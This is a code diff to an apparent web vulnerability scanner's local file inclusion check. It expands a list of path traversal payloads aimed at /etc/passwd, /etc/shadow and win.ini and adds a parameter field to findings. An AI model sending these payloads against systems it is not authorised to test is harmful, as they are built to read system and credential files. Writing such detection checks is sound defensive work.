@@ -2,14 +2,21 @@ import httpx
 from modules.scanner.base_check import BaseCheck, CheckResult
 
 LFI_PAYLOADS = [
-    "../../../etc/passwd",
-    "../../../../etc/passwd",
+    # Deep forms first: the app's working directory can be ten or more levels
+    # below the root, and the depth profile only runs the first few payloads.
+    "../../../../../../../../../../etc/passwd",
+    "../../../../../../../../../../windows/win.ini",
+    "..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
+    "../../../../../../../etc/passwd",
     "../../../../../../etc/passwd",
+    "../../../../etc/passwd",
+    "../../../etc/passwd",
     "../../../etc/shadow",
     "../../../windows/win.ini",
-    "....//....//....//etc/passwd",
+    "....//....//....//....//....//....//....//....//etc/passwd",
     "..\\..\\..\\windows\\win.ini",
     "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd",
+    "C:\\Windows\\win.ini",
     "/etc/passwd",
     "....//....//....//....//etc/passwd",
 ]
@@ -36,6 +43,7 @@ class LfiCheck(BaseCheck):
                                 evidence=f"Payload: {payload}\nStatus: {resp.status_code}",
                                 remediation="Validate file paths. Avoid user input in file operations. Use a whitelist of allowed files.",
                                 cwe="CWE-98",
+                                param=param,
                             ))
                         elif "[fonts]" in body_lower or "[extensions]" in body_lower:
                             results.append(CheckResult(
@@ -46,6 +54,7 @@ class LfiCheck(BaseCheck):
                                 evidence=f"Payload: {payload}\nStatus: {resp.status_code}",
                                 remediation="Validate file paths. Avoid user input in file operations.",
                                 cwe="CWE-98",
+                                param=param,
                             ))
                     except Exception:
                         continue
